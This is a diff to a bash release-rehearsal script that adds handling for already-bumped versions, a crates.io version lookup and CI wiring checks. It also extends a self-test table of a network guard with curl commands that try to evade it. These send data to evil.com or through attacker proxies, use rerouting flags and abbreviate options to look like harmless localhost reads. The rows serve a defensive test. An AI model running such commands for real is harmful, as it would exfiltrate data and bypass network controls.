@@ -63,7 +63,7 @@
 #   rehearse.sh --selftest       the case table: guard must-refuse/must-pass, the stub end to end,
 #                                the judge on fixture nights (both polarities), and the rehearsal
 #                                workflow's wiring against the train that reads its run (wiring())
-#   rehearse.sh --mutants        each planted mutant must turn --selftest RED
+#   rehearse.sh --mutants        each planted mutant must turn --selftest RED; REHEARSE_MUTANT_JOBS at once (4)
 #
 # EXIT  0 GREEN · 1 RED · 2 not_measured (no night to judge, or the box cannot run one) · 3 caller error
 set -uo pipefail
@@ -115,9 +115,9 @@ stages_table() {
     cat <<'STAGES'
 lanes|-|env -u INBOX bash scripts/release/nightly_train.sh --out "$RELEASE_REHEARSAL_TRAIN" --commit "$RELEASE_REHEARSAL_C" ${RELEASE_REHEARSAL_IN_RUN:+--in-run "$RELEASE_REHEARSAL_IN_RUN"}
 t2|-|stage_t2
-bump|-|bash scripts/release/prepare_bump.sh "$V"
+bump|-|stage_bump
 summary|bump|stage_summary
-ship|summary|bash scripts/release/prepare_bump.sh "$V" --ship
+ship|summary|stage_ship
 ap:dogfood|ship|bash scripts/release/autopilot.sh "$V" rehearsal dogfood dogfood
 ap:models|ship|bash scripts/release/autopilot.sh "$V" rehearsal models models
 ap:readiness|ap:models|bash scripts/release/autopilot.sh "$V" rehearsal readiness readiness
@@ -181,15 +181,67 @@ install_guard() {
     printf '%s\n' "$st/guard.env"
 }
 
+# main_already_bumped REPO V -> rc 0 when REPO's workspace Cargo.toml is already at V
+main_already_bumped() {
+    local cur
+    cur=$(sed -n '/^\[workspace.package\]/,/^\[/s/^version *= *"\([^"]*\)".*/\1/p' "$1/Cargo.toml" 2>/dev/null | head -1)
+    [ -n "$cur" ] && [ "$cur" = "$2" ]
+}
+
+# require_crux_cert_if_covered V -> fail-closed CRUX cert check when standing policy covers V
+require_crux_cert_if_covered() {
+    local v=$1 fn pol
+    fn=$(ap_policy_fn scripts/release/autopilot.sh)
+    [ -n "$fn" ] || { echo "STOP autopilot.sh has no ap_policy_applies"; return 1; }
+    pol=$( . <(printf '%s\n' "$fn") && ap_policy_applies "$v" ) || { echo "STOP policy unreadable for $v"; return 1; }
+    case $pol in 1) [ -f "evidence/crux/$v/prompt-certification.json" ] || { echo "STOP missing evidence/crux/$v/prompt-certification.json"; return 1; } ;; 0) ;; *) echo "STOP bad policy '$pol'"; return 1 ;; esac
+}
+
+# stage_bump: prepare_bump.sh on unbumped main; on already-bumped main, prove version/cert/CHANGELOG and cut bump wt
+stage_bump() {
+    if ! main_already_bumped "$PWD" "$V"; then bash scripts/release/prepare_bump.sh "$V"; return $?; fi
+    local c b="$RELEASE_AP/bump" sec_n v_re="${V//./\\.}"
+    c=$(cat -- "$RELEASE_AP/preflight.commit" 2>/dev/null) || { echo "STOP no $RELEASE_AP/preflight.commit"; return 1; }
+    [ "$c" = "${RELEASE_REHEARSAL_C:-}" ] && [ -f "$RELEASE_AP/preflight-$c.verdict" ] || { echo "STOP T-2 did not judge $RELEASE_REHEARSAL_C"; return 1; }
+    bash scripts/bump-version.sh --check || { echo "STOP bump-version.sh --check failed on $V"; return 1; }
+    require_crux_cert_if_covered "$V" || return 1
+    sec_n=$(grep -cE "^## \[$v_re\]( |$)" CHANGELOG.md 2>/dev/null || true)
+    [ "$sec_n" = 1 ] || { echo "STOP CHANGELOG.md has $sec_n section(s) for [$V], expected 1"; return 1; }
+    grep -qF "$MARK" CHANGELOG.md && { echo "STOP CHANGELOG [$V] still carries placeholder"; return 1; }
+    [ ! -e "$b" ] || { echo "STOP $b already exists"; return 1; }
+    git worktree add -q -b "release-$V" "$b" "$c" || { echo "STOP worktree add failed for $c"; return 1; }
+    echo "BUMPED ALREADY: Cargo.toml and CHANGELOG [$V] proved on $c (no duplicate bump)"
+}
+
 # stage_summary: the CHANGELOG paragraph a person writes between the bump and --ship, as a fixed one
 stage_summary() {
     local f="$RELEASE_AP/bump/CHANGELOG.md" s
     [ -f "$f" ] || { echo "no $f: the bump stage left no tree"; return 1; }
     s=$(cat -- "$f"; printf x) || return 1
     s=${s%x}
+    if main_already_bumped "$PWD" "$V" && [[ $s != *"$MARK"* ]]; then
+        awk -v h="## [$V]" 'index($0, h) == 1 {f = 1; next} f && /^## \[/ {exit} f' "$f" > "$RELEASE_AP/release_notes.md"
+        [ -s "$RELEASE_AP/release_notes.md" ] || { echo "the CHANGELOG [$V] section is empty"; return 1; }
+        echo "summary: main already bumped to $V -- proved CHANGELOG [$V] summary (placeholder-free)"
+        return 0
+    fi
     [[ $s == *"$MARK"* ]] || { echo "the CHANGELOG has no placeholder to replace"; return 1; }
     printf '%s' "${s/"$MARK"/"$SUMMARY"}" > "$f" || return 1
     echo "summary: placeholder replaced with the rehearsal's fixed paragraph"
+}
+
+# stage_ship: prepare_bump.sh --ship on unbumped main; on already-bumped main, enforce T-2 GO + version + CHANGELOG
+stage_ship() {
+    if ! main_already_bumped "$PWD" "$V"; then bash scripts/release/prepare_bump.sh "$V" --ship; return $?; fi
+    local c="${RELEASE_REHEARSAL_C:-}" rcpt
+    cd -- "$RELEASE_AP/bump" || { echo "STOP no $RELEASE_AP/bump"; return 1; }
+    rcpt="$RELEASE_AP/preflight-$c.verdict"
+    [ -f "$rcpt" ] && grep -qE "^GO $c( |\$)" "$rcpt" || { echo "STOP no T-2 GO receipt for $c ($rcpt)"; return 1; }
+    grep -qF "$MARK" CHANGELOG.md && { echo "STOP CHANGELOG [$V] still carries placeholder"; return 1; }
+    bash scripts/bump-version.sh --check > /dev/null 2>&1 || { echo "STOP bump-version.sh --check failed"; return 1; }
+    [ -s "$RELEASE_AP/release_notes.md" ] || { echo "STOP release_notes.md is empty for $V"; return 1; }
+    require_crux_cert_if_covered "$V" || return 1
+    printf 'REHEARSED ALREADY-BUMPED %s (Cargo.toml and CHANGELOG [%s] proved; nothing pushed, opened or armed)\n' "$c" "$V"
 }
 
 # ap_policy_fn AUTOPILOT -> the text of its ap_policy_applies function, empty when it has none
@@ -237,13 +289,31 @@ stage_cascade() {
     esac
 }
 
-# default_version SOURCE -> the next release day's version: the lowest V above the workspace version
-# with an open "EPIC: release train V" issue -- the epic the release scripts themselves resolve
-# (lib_release_params.sh release_epic_number). A version with no such epic cannot be cut by them.
+# crates_io_newest -> highest non-yanked aprender version on crates.io (fail closed on read/parse error)
+crates_io_newest() {
+    local v
+    if [ -n "${REHEARSE_CRATES_NEWEST:-}" ]; then
+        [[ $REHEARSE_CRATES_NEWEST =~ ^[0-9]+\.[0-9]+\.[0-9]+$ ]] && { printf '%s\n' "$REHEARSE_CRATES_NEWEST"; return 0; }
+        return 1
+    fi
+    v=$(curl -fsSL --max-time 15 https://index.crates.io/ap/re/aprender 2>/dev/null \
+        | jq -rs '[.[] | select(.yanked != true) | .vers] | .[]' 2>/dev/null \
+        | grep -E '^[0-9]+\.[0-9]+\.[0-9]+$' | sort -V | tail -n 1) || return 1
+    [ -n "$v" ] && printf '%s\n' "$v"
+}
+
+# default_version SOURCE -> workspace version when untagged and strictly above crates.io newest,
+# else the lowest V above the workspace version with an open "EPIC: release train V" issue.
 default_version() {
-    local cur
-    cur=$(sed -n '/^\[workspace.package\]/,/^\[/s/^version *= *"\([^"]*\)".*/\1/p' "$1/Cargo.toml" | head -1)
-    [ -n "$cur" ] || return 1
+    local cur newest
+    cur=$(sed -n '/^\[workspace\.package\]/,/^\[/s/^version *= *"\([^"]*\)".*/\1/p' "$1/Cargo.toml" | head -1)
+    [[ $cur =~ ^[0-9]+\.[0-9]+\.[0-9]+$ ]] || return 1
+    if ! git -C "$1" rev-parse -q --verify "refs/tags/v$cur" >/dev/null 2>&1; then
+        newest=$(crates_io_newest) || { echo "STOP default_version: v$cur is untagged and crates.io index is unreadable" >&2; return 1; }
+        if [ "$cur" != "$newest" ] && [ "$(printf '%s\n%s\n' "$newest" "$cur" | sort -V | tail -n 1)" = "$cur" ]; then
+            printf '%s\n' "$cur"; return 0
+        fi
+    fi
     gh issue list --repo "$REPO" --label epic --state open --limit 200 --json title --jq '.[].title' 2>/dev/null \
         | sed -nE 's/^EPIC: release train ([0-9]+\.[0-9]+\.[0-9]+)( .*)?$/\1/p' | { cat; printf '%s\n' "$cur"; } \
         | sort -uV | awk -v c="$cur" 'f { print; exit } $0 == c { f = 1 }' | grep .
@@ -291,13 +361,13 @@ run_night() {
         fi
         start="$SECONDS"
         run_stage "$st" "$env" "$name" "$cmd" "$v"; rc=$?
-        if [ "$name" = ship ] && [ "$rc" = 0 ] && ! handoff_bump "$st" "$env" "$commit"; then
+        if [ "$name" = ship ] && [ "$rc" = 0 ] && ! handoff_bump "$st" "$env" "$commit" "$v"; then
             printf 'STOP rehearsal: the ship stage made no bump commit on %s that the release steps can read\n' "$commit" >> "$st/logs/ship.log"
             rc=1
         fi
         printf '%s\t%s\t%s\t%s\n' "$name" "$rc" "$(stage_commit "$st" "$name" "$commit")" "$(( SECONDS - start ))" >> "$st/stages.tsv"
     done < <(stages_table)
-    record_bump "$st" "$commit"
+    record_bump "$st" "$commit" "$v"
     judge "$st"
 }
 
@@ -324,11 +394,19 @@ run_stage() {
     s0=$(stat -c %s -- "$st/ap/STATUS" 2>/dev/null) || s0=0
     l0=$(stat -c %s -- "$st/ap/autopilot.log" 2>/dev/null) || l0=0
     before=$(ap_gate_files "$st/ap" 2>/dev/null)
+    if [ -n "${REHEARSE_GH_TOKEN_CMD:-}" ]; then
+        local _tok="" _x=""
+        case $- in *x*) _x=1; set +x ;; esac
+        if ! _tok=$(bash -c -- "$REHEARSE_GH_TOKEN_CMD" 2>/dev/null) || [ -z "$_tok" ] || [[ $_tok == *$'\n'* ]]; then
+            [ -z "$_x" ] || set -x; printf 'STOP rehearsal: REHEARSE_GH_TOKEN_CMD failed\n' > "$log"; return 1
+        fi
+        export GH_TOKEN="$_tok" INFRA_TOKEN="$_tok"; unset _tok; [ -z "$_x" ] || set -x
+    fi
     ( cd "$st/clone" || exit 2
       # shellcheck disable=SC1090
       . "$env" || exit 2
       export WG_STAGE=$name V=$v
-      case $cmd in stage_summary|stage_cascade|stage_t2) "$cmd" ;; *) bash -c -- "$cmd" ;; esac ) > "$log" 2>&1 < /dev/null
+      case $cmd in stage_summary|stage_cascade|stage_t2) "$cmd" ;; stage_bump|stage_ship) "$cmd" ;; *) bash -c -- "$cmd" ;; esac ) > "$log" 2>&1 < /dev/null
     rc=$?
     {
         while IFS= read -r f; do
@@ -345,8 +423,12 @@ run_stage() {
 # release day (B1 quorum Q2 (a)), and autopilot.sh reads it as RELEASE_REHEARSAL_MC. Every write here
 # is inside the state dir.
 handoff_bump() {
-    local st=$1 env=$2 c=$3 h
+    local st=$1 env=$2 c=$3 v=${4:-} h
     h=$(git -C "$st/ap/bump" rev-parse --verify -q HEAD) || return 1
+    if [ "$h" = "$c" ] && [ -n "$v" ] && main_already_bumped "$st/clone" "$v" && git -C "$st/ap/bump" diff --quiet HEAD; then
+        printf 'export RELEASE_REHEARSAL_MC=%q\n' "$h" >> "$env"
+        return 0
+    fi
     [ "$(git -C "$st/ap/bump" rev-parse --verify -q "$h^")" = "$c" ] || return 1
     git -C "$st/clone" update-ref refs/rehearsal/bump "$h" || return 1
     git -C "$st/origin.git" fetch -q "$st/clone" "+refs/rehearsal/bump:refs/heads/main" || return 1
@@ -363,9 +445,15 @@ stage_commit() {
 
 # record_bump STATE C -> bump.msg (the bump commit's message) and bump.parent, when the ship stage made one
 record_bump() {
-    local b="$1/ap/bump" h
+    local b="$1/ap/bump" v=${3:-} h
     h=$(git -C "$b" rev-parse HEAD 2>/dev/null) || return 0
-    [ "$h" != "$2" ] || return 0
+    if [ "$h" = "$2" ]; then
+        [ -n "$v" ] && main_already_bumped "$1/clone" "$v" && git -C "$b" diff --quiet HEAD || return 0
+        git -C "$b" log -1 --format=%B "$h" > "$1/bump.msg" 2>/dev/null
+        printf '%s\n' "$h" > "$1/bump.commit"
+        : > "$1/bump.already"
+        return 0
+    fi
     git -C "$b" log -1 --format=%B "$h" > "$1/bump.msg" 2>/dev/null
     git -C "$b" rev-parse "$h^" > "$1/bump.parent" 2>/dev/null
     printf '%s\n' "$h" > "$1/bump.commit"
@@ -869,25 +957,26 @@ dledger_d7() {
     [ -f "$st/bump.msg" ] || { echo "NOT CLEARED: the ship stage made no bump commit"; return; }
     bad=$(grep -iE '^Co-Authored-By: *Claude' "$st/bump.msg" | grep -vE "^Co-Authored-By: *($FLEET_MODELS) <" | head -1)
     if [ -n "$bad" ]; then echo "OPEN in the bump commit: $bad"
-    elif ! grep -qiE '^Co-Authored-By: *Claude' "$st/bump.msg"; then echo "OPEN in the bump commit: no Co-Authored-By trailer"
+    elif [ ! -f "$st/bump.already" ] && ! grep -qiE '^Co-Authored-By: *Claude' "$st/bump.msg"; then echo "OPEN in the bump commit: no Co-Authored-By trailer"
     elif [ -n "$notrun" ]; then echo "NOT CLEARED: the trailer is right, but its stage did not finish green:$notrun"
     else echo CLEAR; fi
 }
 
 # wiring WORKFLOW TRAIN -> 0 when the rehearsal workflow is wired the way nightly_train.sh --in-run reads its run. The
 # train finds its lane jobs by NAME (INRUN_INLINE_LANES and INRUN_MODELS exactly; "<INRUN_CALLER> / <job>" too) and a
-# job's proof of C by STEP NAME (its two capture prefixes, then C), so a renamed job or step is a lane that reads
-# not_measured every night, and a job named "<INRUN_CALLER> / x" would vote as a lane: nightly.yml holds its lanes
-# inline (DEVOPS-001), so it has none. C is the output of the one job that runs --pick-c; the models and rehearse jobs
-# take it from there, and the lanes take it through the job that runs lanes_pick_c.sh, which is handed it as REF (an
-# empty REF would pick another commit). Each lane job checks out and asserts C and passes only on its own measure job's
-# green. The models job's conclusion is the models lane: it checks out and asserts C, its relay step may not fail
+# job's proof of C by STEP NAME (its three capture prefixes, then C: night-commit, assert, and relay), so a renamed job
+# or step is a lane that reads not_measured every night, and a job named "<INRUN_CALLER> / x" would vote as a lane:
+# nightly.yml holds its lanes inline (DEVOPS-001), so it has none. C is the output of the one job that runs --pick-c;
+# the models and rehearse jobs take it from there, and the lanes take it through the job that runs lanes_pick_c.sh,
+# which is handed it as REF (an empty REF would pick another commit). The gate and night-c jobs emit the night-commit
+# step that night_head and lanes_run capture. Each lane job checks out and asserts C and passes only on its own measure
+# job's green. The models job's conclusion is the models lane: it checks out and asserts C, its relay step may not fail
 # quietly, the relayed step runs only on a bundle the relay named and passes only on green or red, and a step fails the
 # job on anything but green. Another job of the models job's name (the nightly lane's, skipped in a rehearsal) may hold
-# no step the train captures. The night needs the pick, every lane and the models job, or the train reads a run whose
+# no rehearsal-pick assert or relay step. The night needs the pick, every lane and the models job, or the train reads a run whose
 # lanes still run, and hands the train C and its own run.
 wiring() {
-    local wf=$1 tr=$2 bad="" at lat from caller wfl inl models lane lk lks=() mk rk pk pl k b found caps
+    local wf=$1 tr=$2 bad="" at lat from caller wfl inl models lane lk lks=() mk rk pk pl gk nk k b found caps
     [ -f "$wf" ] || { printf '%s is missing' "$wf"; return 1; }
     [ -f "$tr" ] || { printf '%s is missing' "$tr"; return 1; }
     wr_tv() { sed -n "s/^$1=\"\\([^\"]*\\)\"\$/\\1/p" "$tr"; }
@@ -895,10 +984,10 @@ wiring() {
     { [ -n "$caller" ] && [ -n "$wfl" ] && [ -n "$models" ] && [ -n "$inl" ]; } || { printf 'miswired: the train names no INRUN_CALLER, INRUN_WF, INRUN_MODELS or INRUN_INLINE_LANES'; return 1; }
     [ "$from" = ".github/workflows/$WORKFLOW" ] || bad="$bad train(INRUN_FROM=$from)"
     [ "$wfl" = ".github/workflows/$WORKFLOW" ] || bad="$bad train(INRUN_WF=$wfl)"
-    # the train's distinct capture prefixes, in its column order: the assert, then the relay. The in-run read captures
-    #   both; the lanes read (#5087) captures the assert again, which is the same step name, so it counts once
+    # the train's distinct capture prefixes, in file order: night-commit (night_head, lanes_run), assert (inrun_read,
+    #   lanes_run), and relay (inrun_read). Repeated captures of the same prefix are deduped so each counts once
     mapfile -t caps < <(grep -o 'capture("^[^"(]*(?<s>\[0-9a-f\]{40})\$")' "$tr" | sed 's/^capture("^//; s/(?<s>.*$//' | awk '!s[$0]++')
-    [ "${#caps[@]}" -eq 2 ] || { printf 'miswired: the train has %s distinct step-name captures, not 2' "${#caps[@]}"; return 1; }
+    [ "${#caps[@]}" -eq 3 ] || { printf 'miswired: the train has %s distinct step-name captures, not 3' "${#caps[@]}"; return 1; }
     # wr_named NAME -> the key of each job whose name: is NAME; wr_with ERE -> the key of each job with a line matching ERE
     wr_named() { awk -v n="$1" '/^jobs:$/ { j = 1; next } !j { next } /^  [A-Za-z0-9_-]+:$/ { k = substr($1, 1, length($1) - 1); next }
         /^    name: / { v = $0; sub(/^    name: /, "", v); sub(/[ \t]+#.*$/, "", v); if (v == n || (P != "" && index(v, P) == 1)) print k }' P="${2:-}" "$wf"; }
@@ -909,6 +998,20 @@ wiring() {
     # wr_needs BLOCK -> the keys a job block's needs: line names, one per line
     wr_needs() { sed -n 's/^    needs: \[\{0,1\}\([^]]*\)\]\{0,1\}$/\1/p' <<< "$1" | tr -d ' ' | tr ',' '\n'; }
     found=$(wr_named "" "$caller / "); [ -z "$found" ] || bad="$bad $caller(prefix:$(printf '%s' "$found" | tr '\n' ','))"
+    gk=$(wr_with 'nightly_manifest[.]py gate ')
+    if wr_one "$gk"; then b=$(job_block "$wf" "$gk")
+        found=$(wr_step "$b" "      - name: ${caps[0]}\${{ steps.gate.outputs.sha }}")
+        if [ -z "$found" ]; then bad="$bad gate(night-commit)"
+        else
+            grep -qxF "        if: steps.gate.outputs.decision == 'build' || steps.gate.outputs.decision == 'reused'" <<< "$found" \
+                || bad="$bad gate(night-commit-if)"
+        fi
+    else bad="$bad gate(run)"; fi
+    nk=$(wr_with 'LANES_NIGHT_ONLY=1 bash scripts/release/lanes_pick_c[.]sh ')
+    if wr_one "$nk"; then b=$(job_block "$wf" "$nk")
+        found=$(wr_step "$b" "      - name: ${caps[0]}\${{ steps.c.outputs.c }}")
+        [ -n "$found" ] || bad="$bad night-c(night-commit)"
+    else bad="$bad night-c(run)"; fi
     pk=$(wr_with '[$][(]bash scripts/release/rehearse[.]sh --pick-c '); pl=$(wr_with 'bash scripts/release/lanes_pick_c[.]sh c "[$]GITHUB_REPOSITORY" "[$]REF" ')
     wr_one "$pk" || bad="$bad pick(run)"
     at="\${{ needs.${pk%%$'\n'*}.outputs.c }}"
@@ -925,7 +1028,7 @@ wiring() {
         lks+=("$lk"); b=$(job_block "$wf" "$lk"); found=$(wr_needs "$b")
         { grep -qxF "${pl:-none}" <<< "$found" && grep -qxF "measure-$lk" <<< "$found"; } || bad="$bad $lane(needs)"
         grep -qxF "          ref: $lat" <<< "$b" || bad="$bad $lane(checkout-at-C)"
-        found=$(wr_step "$b" "      - name: ${caps[0]}$lat")
+        found=$(wr_step "$b" "      - name: ${caps[1]}$lat")
         grep -qxF "          REF: $lat" <<< "$found" || bad="$bad $lane(assert-C)"
         grep -qxF '        run: bash scripts/release/release_lanes.sh assert-head "$REF"' <<< "$found" || bad="$bad $lane(assert)"
         grep -qxF "      VERDICT: \${{ needs.measure-$lk.outputs.verdict }}" <<< "$b" || bad="$bad $lane(verdict)"
@@ -934,18 +1037,18 @@ wiring() {
     done
     mk=""
     for k in $(wr_named "$models"); do b=$(job_block "$wf" "$k")
-        if grep -qF -e "      - name: ${caps[0]}" -e "      - name: ${caps[1]}" <<< "$b"; then mk="$mk${mk:+$'\n'}$k"; fi
+        if grep -qF -e "      - name: ${caps[1]}$at" -e "      - name: ${caps[2]}" <<< "$b"; then mk="$mk${mk:+$'\n'}$k"; fi
     done
     if wr_one "$mk"; then b=$(job_block "$wf" "$mk")
         grep -qxF "${pk:-none}" <<< "$(wr_needs "$b")" || bad="$bad $models(needs)"
         grep -qxF "      C: $at" <<< "$b" || bad="$bad $models(C)"
         grep -qxF "          ref: $at" <<< "$b" || bad="$bad $models(checkout-at-C)"
-        grep -qxF '          [ "$h" = "$C" ] || { echo "::error::HEAD is $h, not C $C"; exit 1; }' <<< "$(wr_step "$b" "      - name: ${caps[0]}$at")" \
+        grep -qxF '          [ "$h" = "$C" ] || { echo "::error::HEAD is $h, not C $C"; exit 1; }' <<< "$(wr_step "$b" "      - name: ${caps[1]}$at")" \
             || bad="$bad $models(assert)"
         grep -qE '^        run: setsid --wait bash scripts/release/models_nightly\.sh --relay --commit "\$C" .*--measure crux$' <<< "$(wr_step "$b" "        id: relay")" \
             || bad="$bad $models(relay)"
         ! grep -q 'continue-on-error' <<< "$b" || bad="$bad $models(continue-on-error)"
-        found=$(wr_step "$b" "      - name: ${caps[1]}$at")
+        found=$(wr_step "$b" "      - name: ${caps[2]}$at")
         if [ -z "$found" ]; then bad="$bad $models(relayed)"
         else
             grep -qxF "        if: steps.relay.outputs.bundle != ''" <<< "$found" || bad="$bad $models(relayed-if)"
@@ -967,7 +1070,7 @@ wiring() {
         grep -qE '^          RELEASE_REHEARSAL_CRUX_DIR: .*models-crux-relayed' <<< "$b" || bad="$bad $rk(crux-dir)"
     else bad="$bad night(run)"; fi
     if [ -n "$bad" ]; then printf 'miswired:%s' "$bad"; return 1; fi
-    printf '"%s" of %s and "%s", on C by "%s<C>" and "%s<C>"' "$inl" "$wfl" "$models" "${caps[0]}" "${caps[1]}"
+    printf '"%s" of %s and "%s", on C by "%s<C>", "%s<C>" and "%s<C>"' "$inl" "$wfl" "$models" "${caps[0]}" "${caps[1]}" "${caps[2]}"
 }
 # job_block WORKFLOW JOB -> the lines of job JOB, from `  JOB:` to the next job
 job_block() {
@@ -1058,6 +1161,21 @@ selftest() {
     c WRITE curl "$st/clone" --json '{}' https://x
     c WRITE curl "$st/clone" -F f=@a https://x
     c WRITE curl "$st/clone" -T a.tgz https://uploads.github.com/x
+    c WRITE curl "$st/clone" -T a.tgz http://127.0.0.1:8080/x
+    c WRITE curl "$st/clone" -d '{}' http://127.0.0.1.evil.com/x
+    c WRITE curl "$st/clone" -d '{}' http://user@127.0.0.1:8080/x
+    c WRITE curl "$st/clone" --proxy http://evil:8080 -d '{}' http://127.0.0.1:8080/x
+    c WRITE curl "$st/clone" -x http://evil:8080 -d '{}' http://127.0.0.1:8080/x
+    c WRITE curl "$st/clone" --resolve 127.0.0.1:8080:1.2.3.4 -d '{}' http://127.0.0.1:8080/x
+    c WRITE curl "$st/clone" --connect-to 127.0.0.1:8080:evil.com:80 -d '{}' http://127.0.0.1:8080/x
+    c WRITE curl "$st/clone" -L -d '{}' http://127.0.0.1:8080/x
+    c WRITE curl "$st/clone" -d '{}' http://127.0.0.1:8080/a https://evil.com/b
+    c WRITE curl "$st/clone" -K "$st/tmp/cfg" http://127.0.0.1:8080/x
+    c WRITE curl "$st/clone" --data-raw={} https://evil.com/b http://127.0.0.1:8080/a
+    c WRITE curl "$st/clone" --socks5=evil:1080 -d '{}' http://127.0.0.1:8080/x
+    c WRITE curl "$st/clone" -sSLd '{}' https://api.github.com/x
+    c WRITE curl "$st/clone" -d '{}' -- http://127.0.0.1:8080/x -H https://evil.com/b
+    c WRITE curl "$st/clone" -X DELETE http://127.0.0.1:8080/x
     c WRITE ssh "$st/clone" -o BatchMode=yes gx10 bash -s
     c WRITE scp "$st/clone" a gx10:b
     c WRITE sftp "$st/clone" gx10
@@ -1113,7 +1231,26 @@ selftest() {
     c READ curl "$st/clone" -X GET https://x
     c READ curl "$st/clone" -H 'If-None-Match: x' -o "$st/tmp/f" https://x
     c READ curl "$st/clone" -sSf -D "$st/tmp/h" https://x
+    c READ curl "$st/clone" -sS -o "$st/tmp/b" -H 'Content-Type: application/json' -d '{"a":1}' http://127.0.0.1:32560/api/chat
+    c READ curl "$st/clone" --connect-timeout 5 -d '{"a":1}' http://127.0.0.1:32560/api/chat
+    c WRITE curl "$st/clone" --dat x https://evil.com
+    c WRITE curl "$st/clone" --jso '{}' https://evil.com
+    c WRITE curl "$st/clone" --upload f http://127.0.0.1:8080/
+    c WRITE curl "$st/clone" --req POST https://evil.com
+    c WRITE curl "$st/clone" --req=DELETE http://127.0.0.1:8080/
+    c WRITE curl "$st/clone" --loc -d x http://127.0.0.1:8080/
+    c WRITE curl "$st/clone" --expand-data x http://127.0.0.1:8080/
+    c WRITE curl "$st/clone" --conf f http://127.0.0.1:8080/
+    c WRITE curl "$st/clone" --pro http://p:8080 -d x http://127.0.0.1:8080/
+    c WRITE curl "$st/clone" --ur https://evil.com -d x http://127.0.0.1:8080/
+    c WRITE curl "$st/clone" --data-r -o https://evil.com http://127.0.0.1:8080/
+    c WRITE curl "$st/clone" --proxy-header -o -d pwn https://evil.com
+    c WRITE curl "$st/clone" --user-a -o -d pwn https://evil.com
+    c WRITE curl "$st/clone" --output-dir -o -d pwn https://evil.com
+    c WRITE curl "$st/clone" -r -o -d pwn https://evil.com
+    c READ curl "$st/clone" -fsSI --proto '=https' --tlsv1.2 --connect-timeout 10 --max-time 30 https://x
     printf '  %s guard rows\n' "$((pass))"
+    selftest_runner
     selftest_stub
     selftest_seams
     selftest_cascade
@@ -1125,6 +1262,12 @@ selftest() {
     selftest_lanes_argv
     selftest_after_c
     selftest_wiring
+    selftest_total || return # a line added below cannot turn a red table green
+}
+
+# The case table's own end: the total, and rc 0 only when no row broke. A function, so a row can run it: a mutant's
+# table stops at its first broken row and never reaches this.
+selftest_total() {
     printf -- '--- %s/%s rows ---\n' "$pass" "$((pass + fail))"
     [ "$fail" -eq 0 ]
 }
@@ -1246,6 +1389,65 @@ selftest_seams() {
     hb handoff_one_bump_commit_becomes_main 0 1
     hb handoff_no_bump_commit_refuses 1 0
     hb handoff_two_commits_on_c_refuses 1 2
+    # default_version: untagged workspace version above crates.io wins; unreadable stops loudly (no fallthrough)
+    local dv="$s/dv" got_dv err_dv; mkdir -p "$dv/bin"
+    printf '#!/usr/bin/env bash\nprintf "EPIC: release train 0.84.0\\n"\n' > "$dv/bin/gh" && chmod +x "$dv/bin/gh"
+    g() { git -c user.name=t -c user.email=t@t -c commit.gpgsign=false -c core.hooksPath=/dev/null "$@"; }
+    printf '[workspace.package]\nversion = "0.83.0"\n' > "$dv/Cargo.toml"
+    g -C "$dv" init -q -b main && g -C "$dv" add Cargo.toml && g -C "$dv" commit -q -m init
+    got_dv=$(PATH="$dv/bin:$PATH" REHEARSE_CRATES_NEWEST=0.82.0 default_version "$dv") || got_dv=""
+    [ "$got_dv" = "0.83.0" ] && pass=$((pass + 1)) || { printf '  BROKE default_version_bumped_untagged got=%s\n' "$got_dv"; fail=$((fail + 1)); }
+    got_dv=$(PATH="$dv/bin:$PATH" REHEARSE_CRATES_NEWEST=0.83.0 default_version "$dv" 2>/dev/null) || got_dv=""
+    [ "$got_dv" = "0.84.0" ] && pass=$((pass + 1)) || { printf '  BROKE default_version_not_above_crates got=%s\n' "$got_dv"; fail=$((fail + 1)); }
+    rc=0; got_dv=$(PATH="$dv/bin:$PATH" REHEARSE_CRATES_NEWEST=UNREADABLE default_version "$dv" 2>"$dv/err") || rc=$?
+    err_dv=$(cat "$dv/err")
+    if [ "$rc" != 0 ] && [ -z "$got_dv" ] && [[ $err_dv == *unreadable* ]]; then pass=$((pass + 1))
+    else printf '  BROKE default_version_unreadable_crates rc=%s got=%s err=%s\n' "$rc" "$got_dv" "$err_dv"; fail=$((fail + 1)); fi
+    g -C "$dv" tag v0.83.0
+    got_dv=$(PATH="$dv/bin:$PATH" REHEARSE_CRATES_NEWEST=0.82.0 default_version "$dv" 2>/dev/null) || got_dv=""
+    [ "$got_dv" = "0.84.0" ] && pass=$((pass + 1)) || { printf '  BROKE default_version_already_tagged got=%s\n' "$got_dv"; fail=$((fail + 1)); }
+    # handoff_bump + stage_summary on already-bumped main
+    local hbb="$s/hb-bumped" hb_c hb_v="0.83.0"; mkdir -p "$hbb/ap"
+    g clone -q --bare "$dv" "$hbb/origin.git" && g clone -q "$hbb/origin.git" "$hbb/clone" && g -C "$hbb/clone" worktree add -q --detach "$hbb/ap/bump" HEAD
+    hb_c=$(g -C "$hbb/clone" rev-parse HEAD); : > "$hbb/env"
+    handoff_bump "$hbb" "$hbb/env" "$hb_c" "$hb_v" && grep -qx "export RELEASE_REHEARSAL_MC=$hb_c" "$hbb/env" && pass=$((pass + 1)) || { printf '  BROKE handoff_already_bumped_accepts_c\n'; fail=$((fail + 1)); }
+    printf '# C\n## [%s] - 2026-12-23\n\nSummary.\n' "$hb_v" > "$hbb/ap/bump/CHANGELOG.md"
+    (cd "$hbb/clone" && RELEASE_AP="$hbb/ap" V="$hb_v" stage_summary >/dev/null 2>&1) && [ -s "$hbb/ap/release_notes.md" ] && pass=$((pass + 1)) || { printf '  BROKE stage_summary_bumped_with_section\n'; fail=$((fail + 1)); }
+    printf '# C\n## [Unreleased]\n' > "$hbb/ap/bump/CHANGELOG.md"
+    ! (cd "$hbb/clone" && RELEASE_AP="$hbb/ap" V="$hb_v" stage_summary >/dev/null 2>&1) && pass=$((pass + 1)) || { printf '  BROKE stage_summary_bumped_without_section\n'; fail=$((fail + 1)); }
+    # rehearse.sh + real autopilot.sh join on bumped main (3 autopilot MC/C cases total)
+    local aj="$s/ap-join" aj_bin="$s/ap-join-bin" aj_v="9.9.9" aj_c aj_uc aj_mc2 aj_o
+    mkdir -p "$aj/scripts/release" "$aj/scripts/lib" "$aj/evidence/crux/$aj_v" "$aj/src" "$aj_bin"
+    cp "$SCRIPT_DIR/autopilot.sh" "$SCRIPT_DIR/lib_release_params.sh" "$SCRIPT_DIR/lib_rehearsal.sh" "$aj/scripts/release/"
+    printf '#!/usr/bin/env bash\nexit 0\n' > "$aj/scripts/release/nightly_train.sh"
